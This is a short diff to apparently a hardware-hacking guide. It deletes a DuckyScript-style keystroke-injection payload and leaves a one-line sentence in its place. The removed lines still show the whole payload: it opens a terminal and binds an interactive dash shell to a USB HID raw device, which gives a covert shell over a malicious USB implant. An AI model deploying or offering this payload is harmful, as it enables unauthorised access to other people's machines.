@@ -147,25 +147,5 @@ launchstshell(){
 }
 ```
 
-This can then be taken to a payload:
-
-```
-DELAY 1000
-GUI
-DELAY 500
-STRINGLN Terminal
-STRINGLN_BLOCK
-launchstshell(){
-	RSHELL="/bin/dash"
-	HIDDEV=$(dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g")
-	if [ ! -z "$HIDDEV" ]; then
-		echo "launching shell on /dev/$HIDDEV"
-		$RSHELL -c "$RSHELL -i < /dev/$HIDDEV > /dev/$HIDDEV 2>&1"
-	else 
-		echo "Unable to launch shell, no known device"
-	fi
-}
-END_STRINGLN
-STRINGLN launchstshell
-``` 
+This can then be taken to a payload.
 
